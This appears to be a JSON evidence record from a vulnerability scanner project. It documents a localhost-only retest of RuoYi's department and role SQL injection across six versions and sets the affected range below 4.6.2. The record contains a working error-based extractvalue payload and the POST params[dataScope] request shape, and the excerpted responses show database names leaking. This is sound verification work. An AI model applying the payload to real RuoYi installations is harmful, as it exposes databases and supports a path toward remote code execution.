@@ -1,0 +1,460 @@
+{
+  "schema": 1,
+  "checked_at": "2026-12-30T07:00:37.579276+00:00",
+  "plugin": "plugins/ruoyi/sql_inject_dept.py",
+  "target_scope": "loopback_only",
+  "affected_versions_before": ">=3.0",
+  "affected_versions_after": ">=3.0,<4.6.2",
+  "old_record": {
+    "source": "lab/REAL-RUOYI.md（2026-07-17 阶段九记录，原文保留未改）",
+    "version": "4.7.8",
+    "claimed_status": "CONFIRMED",
+    "claimed_response": "HTTP 200，响应含 XPATH syntax error: '~ry~'，泄露 database() = ry（与同份记录的 role 注入相同）",
+    "note": "旧记录未写明账号条件；当时 sql_inject_dept（提交 11f154f）使用空 Cookie 头与旧载荷 and extractvalue(1, concat(0x7e,(select database()),0x7e))，判定规则为 '运行时异常' in text or 'database()' in text；来源无法确定（与 role 同样的证据限制，见 evidence/21）"
+  },
+  "recheck": {
+    "method": "官方标签源码自编译 + JDK8 + 独立 MySQL，仅 127.0.0.1；当前插件用 admin 登录真实会话；同时沿用旧记录载荷原样复测 admin / 未认证 / 旧硬编码 Cookie 三种条件",
+    "payload": "and extractvalue(1, concat(0x7e,(select database()),0x7e))",
+    "versions": [
+      "4.6.0",
+      "4.6.1",
+      "4.6.2",
+      "4.7.8",
+      "4.8.0",
+      "4.8.3"
+    ],
+    "results": [
+      {
+        "version": "4.6.0",
+        "target": "http://127.0.0.1:18122/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "CONFIRMED",
+            "evidence": "响应含 MySQL extractvalue 求值报错特征（XPATH syntax error），且基线请求无此特征"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 3195,
+              "has_xpath": false,
+              "excerpt": "[{\"searchValue\":null,\"createBy\":\"admin\",\"createTime\":\"2026-12-27 17:39:06\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"params\":{},\"deptId\":100,\"parentId\":0"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 1122,
+              "has_xpath": true,
+              "has_database_literal": true,
+              "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_460~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-bdb2d595/lab/version_matrix/src/v4.6.0/ru"
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18122/login",
+            "length": 3911,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html  lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18122/login",
+            "length": 3911,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html  lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-"
+          }
+        }
+      },
+      {
+        "version": "4.6.1",
+        "target": "http://127.0.0.1:18126/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "CONFIRMED",
+            "evidence": "响应含 MySQL extractvalue 求值报错特征（XPATH syntax error），且基线请求无此特征"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 3195,
+              "has_xpath": false,
+              "excerpt": "[{\"searchValue\":null,\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:45:40\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"params\":{},\"deptId\":100,\"parentId\":0"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 1122,
+              "has_xpath": true,
+              "has_database_literal": true,
+              "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_461~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-bdb2d595/lab/version_matrix/src/v4.6.1/ru"
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18126/login",
+            "length": 3999,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18126/login",
+            "length": 3999,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          }
+        }
+      },
+      {
+        "version": "4.6.2",
+        "target": "http://127.0.0.1:18127/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "SAFE",
+            "evidence": "注入后未出现 MySQL 求值报错特征，且基线与注入响应一致"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 3195,
+              "has_xpath": false,
+              "excerpt": "[{\"searchValue\":null,\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:45:42\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"params\":{},\"deptId\":100,\"parentId\":0"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 3195,
+              "has_xpath": false,
+              "has_database_literal": false,
+              "excerpt": "[{\"searchValue\":null,\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:45:42\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"params\":{},\"deptId\":100,\"parentId\":0,\"ancestors\":\"0\",\"deptName\":\"若依科技\",\"orderNum\":\"0\",\"leader\":\"若依\",\"phone\":\"15888888888\",\"email\":\"ry@qq"
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18127/login",
+            "length": 4004,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18127/login",
+            "length": 4004,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          }
+        }
+      },
+      {
+        "version": "4.7.8",
+        "target": "http://127.0.0.1:18128/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "SAFE",
+            "evidence": "注入后未出现 MySQL 求值报错特征，且基线与注入响应一致"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "excerpt": "[{\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:45:45\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"deptId\":100,\"parentId\":0,\"ancestors\":\"0\",\"deptName\":\"若依"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "has_database_literal": false,
+              "excerpt": "[{\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:45:45\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"deptId\":100,\"parentId\":0,\"ancestors\":\"0\",\"deptName\":\"若依科技\",\"orderNum\":0,\"leader\":\"若依\",\"phone\":\"15888888888\",\"email\":\"ry@qq.com\",\"status\":\"0\",\"delFlag\":\"0\","
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18128/login",
+            "length": 3879,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18128/login",
+            "length": 3879,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          }
+        }
+      },
+      {
+        "version": "4.8.0",
+        "target": "http://127.0.0.1:18102/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "SAFE",
+            "evidence": "注入后未出现 MySQL 求值报错特征，且基线与注入响应一致"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "excerpt": "[{\"createBy\":\"admin\",\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"deptId\":100,\"parentId\":0,\"ancestors\":\"0\",\"deptName\":\"若依"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "has_database_literal": false,
+              "excerpt": "[{\"createBy\":\"admin\",\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":null,\"deptId\":100,\"parentId\":0,\"ancestors\":\"0\",\"deptName\":\"若依科技\",\"orderNum\":0,\"leader\":\"若依\",\"phone\":\"15888888888\",\"email\":\"ry@qq.com\",\"status\":\"0\",\"delFlag\":\"0\","
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18102/login",
+            "length": 3905,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18102/login",
+            "length": 3905,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          }
+        }
+      },
+      {
+        "version": "4.8.3",
+        "target": "http://127.0.0.1:18125/",
+        "checks": {
+          "admin_login": {
+            "ok": true,
+            "reason": "ok"
+          },
+          "current_plugin": {
+            "status": "SAFE",
+            "evidence": "注入后未出现 MySQL 求值报错特征，且基线与注入响应一致"
+          },
+          "admin_old_payload": {
+            "control": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "excerpt": "[{\"ancestors\":\"0\",\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:26:31\",\"delFlag\":\"0\",\"deptId\":100,\"deptName\":\"若依科技\",\"email\":\"ry@qq.com\",\"leader\":\"若依\",\"orderNum"
+            },
+            "inject": {
+              "http_status": 200,
+              "length": 2865,
+              "has_xpath": false,
+              "has_database_literal": false,
+              "excerpt": "[{\"ancestors\":\"0\",\"createBy\":\"admin\",\"createTime\":\"2026-12-30 13:26:31\",\"delFlag\":\"0\",\"deptId\":100,\"deptName\":\"若依科技\",\"email\":\"ry@qq.com\",\"leader\":\"若依\",\"orderNum\":0,\"parentId\":0,\"parentName\":null,\"phone\":\"15888888888\",\"remark\":null,\"status\":\"0\",\"updateBy\":null,"
+            }
+          },
+          "unauthenticated_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18125/login",
+            "length": 3905,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          },
+          "old_hardcoded_cookie_old_payload": {
+            "http_status": 200,
+            "final_url": "http://127.0.0.1:18125/login",
+            "length": 3905,
+            "has_xpath": false,
+            "has_database_literal": false,
+            "excerpt": "<!DOCTYPE html>\r\n<html lang=\"zh\">\r\n<head>\r\n    <meta charset=\"utf-8\">\r\n    <meta name=\"viewport\" content=\"width=device-w"
+          }
+        }
+      }
+    ]
+  },
+  "version_boundary_source": "官方源码与修复提交 e1cab589f2（2021-05-27「修复两处存在SQL注入漏洞问题」）：SysDeptServiceImpl.selectDeptList 带 @DataScope(deptAlias=\"d\")，v4.6.0/v4.6.1 DataScopeAspect.doBefore 无 clearDataScope，v4.6.2/v4.7.0/v4.7.8/v4.8.0/v4.8.3 有 clearDataScope，切面会清空外部 params[dataScope]。",
+  "conclusion": "确认 sql_inject_dept 的修复边界为 v4.6.2：4.6.0/4.6.1 仍 CONFIRMED，4.6.2、4.7.8、4.8.0、4.8.3 均 SAFE；最终 affected_versions 定为 >=3.0,<4.6.2。",
+  "old_vs_new": [
+    {
+      "version": "4.7.8",
+      "old_record_status": "CONFIRMED (2026-07-17 lab/REAL-RUOYI.md)",
+      "new_real_status": "SAFE",
+      "match": false,
+      "note": "官方 4.7.8 自编译复测 SAFE；与 role 一样旧记录无法在官方 tag 复现，来源无法确定（仿真靶场假设因时间线不符已排除；lab/VULN-REINTRODUCE.md 的回退 mapper 仅候选）"
+    },
+    {
+      "version": "4.6.0",
+      "old_record_status": "未单列",
+      "new_real_status": "CONFIRMED",
+      "match": true
+    },
+    {
+      "version": "4.6.1",
+      "old_record_status": "未单列",
+      "new_real_status": "CONFIRMED",
+      "match": true
+    },
+    {
+      "version": "4.6.2",
+      "old_record_status": "未单列",
+      "new_real_status": "SAFE",
+      "match": true
+    },
+    {
+      "version": "4.8.0",
+      "old_record_status": "未单列",
+      "new_real_status": "SAFE",
+      "match": true
+    },
+    {
+      "version": "4.8.3",
+      "old_record_status": "未单列",
+      "new_real_status": "SAFE",
+      "match": true
+    }
+  ],
+  "chain_step_check": {
+    "plugin": "plugins/chain/sql_to_rce_steps.py::SQLInjectExtractPlugin",
+    "get_dataScope_before_fix": [
+      {
+        "version": "4.6.0",
+        "target": "http://127.0.0.1:18122/",
+        "login_ok": true,
+        "chain_plugin": {
+          "status": "SAFE",
+          "evidence": "未检测到 SQL 注入"
+        },
+        "raw_get": {
+          "http_status": 200,
+          "length": 32,
+          "has_xpath": false,
+          "has_database_literal": false,
+          "excerpt": "{\"msg\":\"不支持' GET'请求\",\"code\":500}"
+        }
+      },
+      {
+        "version": "4.6.1",
+        "target": "http://127.0.0.1:18126/",
+        "login_ok": true,
+        "chain_plugin": {
+          "status": "SAFE",
+          "evidence": "未检测到 SQL 注入"
+        },
+        "raw_get": {
+          "http_status": 200,
+          "length": 32,
+          "has_xpath": false,
+          "has_database_literal": false,
+          "excerpt": "{\"msg\":\"不支持' GET'请求\",\"code\":500}"
+        }
+      }
+    ],
+    "get_shape_conclusion": "原步骤用 GET /system/role/list 的 query 参数 dataScope，在官方 4.6.0/4.6.1 均返回 HTTP 200 {\"msg\":\"不支持' GET'请求\",\"code\":500}，插件判 SAFE，不成立；该形态与真实 POST params[dataScope] 注入不同。",
+    "post_params_datascope_after_fix": [
+      {
+        "version": "4.6.0",
+        "target": "http://127.0.0.1:18122/",
+        "login_ok": true,
+        "plugin_status": "CONFIRMED",
+        "plugin_evidence": "SQL注入成功，数据库名: ry_factory_460",
+        "db_name": "ry_factory_460",
+        "http_status": 200,
+        "length": 1201,
+        "has_xpath": true,
+        "has_database_literal": true,
+        "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_460~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-b"
+      },
+      {
+        "version": "4.6.1",
+        "target": "http://127.0.0.1:18126/",
+        "login_ok": true,
+        "plugin_status": "CONFIRMED",
+        "plugin_evidence": "SQL注入成功，数据库名: ry_factory_461",
+        "db_name": "ry_factory_461",
+        "http_status": 200,
+        "length": 1201,
+        "has_xpath": true,
+        "has_database_literal": true,
+        "excerpt": "{\"msg\":\"运行时异常:\\r\\n### Error querying database.  Cause: java.sql.SQLException: XPATH syntax error: '~ry_factory_461~'\\r\\n### The error may exist in URL [jar:file:/D:/HZR_PROJECTS/ruoyi-scan/.worktrees/feat-auto-20261226-b"
+      },
+      {
+        "version": "4.6.2",
+        "target": "http://127.0.0.1:18127/",
+        "login_ok": true,
+        "plugin_status": "SAFE",
+        "plugin_evidence": "未检测到 SQL 注入",
+        "db_name": null,
+        "http_status": 200,
+        "length": 634,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"rows\":[{\"searchValue\":null,\"createBy\":null,\"createTime\":\"2026-12-30 13:45:42\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"params\":{},\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dat"
+      },
+      {
+        "version": "4.7.8",
+        "target": "http://127.0.0.1:18128/",
+        "login_ok": true,
+        "plugin_status": "SAFE",
+        "plugin_evidence": "未检测到 SQL 注入",
+        "db_name": null,
+        "http_status": 200,
+        "length": 610,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-30 13:45:45\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFl"
+      },
+      {
+        "version": "4.8.0",
+        "target": "http://127.0.0.1:18102/",
+        "login_ok": true,
+        "plugin_status": "SAFE",
+        "plugin_evidence": "未检测到 SQL 注入",
+        "db_name": null,
+        "http_status": 200,
+        "length": 951,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":3,\"rows\":[{\"createBy\":null,\"createTime\":\"2026-12-26 23:16:44\",\"updateBy\":null,\"updateTime\":null,\"remark\":\"超级管理员\",\"roleId\":1,\"roleName\":\"超级管理员\",\"roleKey\":\"admin\",\"roleSort\":\"1\",\"dataScope\":\"1\",\"status\":\"0\",\"delFl"
+      },
+      {
+        "version": "4.8.3",
+        "target": "http://127.0.0.1:18125/",
+        "login_ok": true,
+        "plugin_status": "SAFE",
+        "plugin_evidence": "未检测到 SQL 注入",
+        "db_name": null,
+        "http_status": 200,
+        "length": 610,
+        "has_xpath": false,
+        "has_database_literal": false,
+        "excerpt": "{\"total\":2,\"code\":0,\"msg\":null,\"rows\":[{\"roleId\":1,\"admin\":true,\"createBy\":null,\"createTime\":\"2026-12-30 13:26:31\",\"dataScope\":\"1\",\"delFlag\":\"0\",\"deptIds\":null,\"flag\":false,\"menuIds\":null,\"permissions\":null,\"remark\":\"超级管"
+      }
+    ],
+    "post_shape_conclusion": "步骤改为 POST /system/role/list 的表单参数 params[dataScope] 后，官方 4.6.0/4.6.1 实测 CONFIRMED 并提取到数据库名，4.6.2/4.7.8/4.8.0/4.8.3 实测 SAFE；chains/ruoyi_sql_to_rce.py 的 affected_versions 同步定为 >=4.0,<4.6.2。",
+    "post_raw_fields_note": "POST params[dataScope]（and extractvalue(1,concat(0x7e,(select database()),0x7e))）在 4.6.0/4.6.1/4.6.2/4.7.8/4.8.0/4.8.3 的原始响应字段（HTTP 状态、长度、XPATH/database 字面量、摘录）"
+  }
+}
